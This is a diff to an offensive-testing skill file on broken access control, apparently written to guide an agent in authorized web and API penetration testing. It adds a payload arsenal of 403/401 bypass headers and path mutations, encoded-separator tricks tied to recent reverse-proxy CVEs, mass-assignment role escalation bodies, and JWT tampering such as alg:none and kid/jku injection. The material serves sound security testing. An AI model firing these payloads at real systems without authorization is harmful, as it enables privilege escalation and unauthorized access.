@@ -1,7 +1,7 @@
 ---
 name: godmode-access-control
-description: "Broken access control for authorized web and API testing (OWASP A01, the #1 risk): vertical and horizontal privilege escalation, forced browsing to unlinked/admin resources, missing function-level authorization, role/path/method-based bypasses, and client-side-only controls. Covers URL and parameter tampering, HTTP method and header override bypasses (X-Original-URL, X-Forwarded-For, X-HTTP-Method-Override), path normalization/traversal-to-bypass, referer/role-flag trust, multi-step flow and state bypasses, and JWT/role-claim tampering overlap. Complements godmode-idor (object-level). Load when testing authorization boundaries, admin panels, role separation, or multi-tenant function access."
-version: "1.0.0"
+description: "Broken access control for authorized web and API testing (OWASP A01, the #1 risk): vertical and horizontal privilege escalation, forced browsing to unlinked/admin resources, missing function-level authorization, role/path/method-based bypasses, and client-side-only controls. Covers URL and parameter tampering, HTTP method and header override bypasses (X-Original-URL, X-Forwarded-For, X-HTTP-Method-Override), reverse-proxy/app path-normalization desync (Traefik/Caddy/nginx CVEs), referer/role-flag trust, multi-step flow and state bypasses, and JWT/role-claim tampering overlap. Companion arsenal.md (403/401 bypass + escalation payloads) and bypasses.md. Complements godmode-idor (object-level). Load when testing authorization boundaries, admin panels, role separation, or multi-tenant function access."
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: web
 surface: "Web application / API"
@@ -79,6 +79,21 @@ sources:
   - title: "HackTricks — Access control / 403 & 401 bypass"
     url: "https://book.hacktricks.xyz/pentesting-web/403-and-401-bypasses"
     kind: research
+  - title: "Traefik security advisory GHSA-gm3x-23wp-hc2c (CVE-2025-66490) — path-normalization matcher bypass"
+    url: "https://github.com/traefik/traefik/security/advisories/GHSA-gm3x-23wp-hc2c"
+    date: "2025"
+    kind: advisory
+  - title: "Praetorian — Reverse-proxy header-smuggling / normalization auth bypasses (Fabio, OAuth2-proxy)"
+    url: "https://www.praetorian.com/blog/"
+    date: "2025"
+    kind: research
+  - title: "Joshua Rogers — nginx proxy_pass URL decoding/normalization is dangerous"
+    url: "https://joshua.hu/proxy-pass-nginx-decoding-normalizing-url-path-dangerous"
+    date: "2025"
+    kind: research
+  - title: "nomore403 — 40X bypass automation (verb/header/path/encoding)"
+    url: "https://github.com/devploit/nomore403"
+    kind: tool
 ---
 
 # Broken Access Control — Offensive Testing Methodology
@@ -215,13 +230,61 @@ ffuf -u https://target/FUZZ -w admin-wordlist.txt -mc 200,201,204,301,302,403 -H
 
 ---
 
+## Payload Arsenal
+
+The curated 403/401 and escalation sets below cover the common path; the **exhaustive matrix** (every method/header/path-mutation permutation, per-proxy normalization tricks, role-flag and JWT escalation payloads, and the matching `nomore403`/`ffuf` automation) is in [`arsenal.md`](arsenal.md). Each entry is tied to the control it defeats.
+
+### 403 / 401 bypass — the high-yield subset (apply against any guard)
+
+```http
+# method + override
+POST /admin        PUT /admin        PATCH /admin        TRACE /admin       <arbitrary> /admin
+X-HTTP-Method-Override: GET      X-Method-Override: GET      X-HTTP-Method: GET
+# source-trust headers (app thinks the request is internal/localhost/admin-host)
+X-Original-URL: /admin           X-Rewrite-URL: /admin
+X-Forwarded-For: 127.0.0.1       X-Real-IP: 127.0.0.1       Client-IP: 127.0.0.1
+X-Forwarded-Host: localhost      X-Custom-IP-Authorization: 127.0.0.1       Host: localhost
+Referer: https://target/admin
+# path normalization desync (front-end ACL matches literal, app routes normalized)
+/admin/   /admin/.   /admin//   /./admin   /admin%20   /admin%09   /admin?   /admin#
+/admin..;/   /admin;/   /%2e/admin   /admin%2f   /ADMIN   /Admin   /admin.json   /admin;.css
+/%61dmin   /adm%69n   (encode one letter)   //admin   /./admin/./
+# encoded-char matcher bypass (Traefik CVE-2025-66490 class: %2f %5c %00 %3b %3f %23)
+/prefix%2f..%2fadmin   /documents%5c..%5cadmin   /app%23/admin   /app%3f/admin
+# double / overlong encoding
+/%252e%252e/admin      /%c0%af admin
+```
+
+### Role-flag / mass-assignment escalation
+
+```text
+POST /api/users              {"email":"x","role":"admin"}        {"roles":["admin"]}
+PATCH /api/users/self        {"isAdmin":true}  {"is_staff":true}  {"admin":1}  {"verified":true}
+hidden fields to try: role roles isAdmin is_admin is_staff group groupId permissions
+                      tenantId orgId accountType plan verified approved balance credit
+```
+
+### Token / claim tamper (test whether a *tampered role* grants function access)
+
+```text
+JWT: alg:none ; {"role":"admin"} re-signed with cracked HMAC ; kid/jku/x5u injection
+Opaque cookie: role=user->admin ; group/tenant id swap ; base64 role blob flip
+GraphQL: call admin-only mutations directly (introspection lists them)
+```
+
+---
+
 ## Current Techniques & Recent CVEs
 
-Broken access control is mostly per-app logic; "current" is methodology plus the OWASP data. Verify any CVE before citing.
+Broken access control is mostly per-app logic, but 2025–2026 brought a wave of **reverse-proxy ↔ application path-normalization** CVEs — the enforcing tier and the routing tier disagree about the path. Verify any CVE/version against the vendor advisory before citing.
 
 | Date | Technique / fact | Applies to | Notes / Source |
 |---|---|---|---|
 | 2021 / 2025 | **A01 is #1** — OWASP found broken access control in essentially all tested apps; maps to CWE-284/862/863/425 | all web/APIs | OWASP Top 10 A01:2021 and 2025 edition |
+| 2025 | **Traefik path-normalization matcher bypass (CVE-2025-66490)** — requests with encoded restricted chars (`%2f %5c %00 %3b %3f %23`) slip past `Path`/`PathPrefix`/`PathRegex` matchers, reaching routes/ACLs they shouldn't | Traefik < 2.11.32 and 2.11.31–3.6.2 | GHSA-gm3x-23wp-hc2c — upgrade; mirrors the classic proxy↔app desync |
+| 2025 | **Caddy reverse-proxy ACL bypass (GHSA-4xrr-hq4w-6vf4)** — `/do%5ccuments/` (encoded backslash) bypasses a `/documents/*` restriction when the upstream uses `try_files`; outcome depends on `route` ordering | Caddy reverse-proxy configs | encoded-separator normalization differential |
+| 2025 | **nginx `proxy_pass` decode/normalize differential** — in common configs nginx decodes+normalizes the proxied path, creating a front/back path disagreement an ACL can't see | nginx reverse proxies | Joshua Rogers research; also "off-by-slash" source-code leak class |
+| 2025 | **Reverse-proxy header-smuggling auth bypass** — hop-by-hop header stripping + underscore↔hyphen header normalization defeat forward-auth (Fabio CVE-2025-48865, OAuth2-proxy CVE-2025-64484) | sidecar/forward-auth proxies | Praetorian — same proxy-trust class as Apache CVE-2022-31813 |
 | ongoing | **403/401 bypass via path & header confusion** — `X-Original-URL`, `X-Forwarded-For: 127.0.0.1`, `/..;/`, normalization gaps between proxy and app | apps behind reverse proxies/API gateways | PortSwigger / HackTricks 403-bypass |
 | ongoing | **Missing function-level auth** — admin mutations/endpoints reachable by direct request; UI-only hiding | REST/GraphQL | OWASP; GraphQL introspection reveals admin ops |
 | ongoing | **Role-flag / mass-assignment escalation** — `role=admin`/`isAdmin=true` accepted on create/update | apps trusting client role fields | pair with `godmode-idor` mass-assignment |
@@ -240,7 +303,7 @@ Broken access control is mostly per-app logic; "current" is methodology plus the
 - content-type flip (json<->form<->xml) if authz keys off one parser
 ```
 
-Always vary one dimension at a time so you learn which inconsistency the bypass exploits — that detail is the remediation.
+Always vary one dimension at a time so you learn which inconsistency the bypass exploits — that detail is the remediation. The **full bypass playbook** — the complete 403/401 permutation matrix, per-proxy normalization CVE payloads (Traefik/Caddy/nginx encoded-separator tricks), flow-state and token-tamper escalation, and `nomore403`/`ffuf` automation — is in [`bypasses.md`](bypasses.md).
 
 ---
 
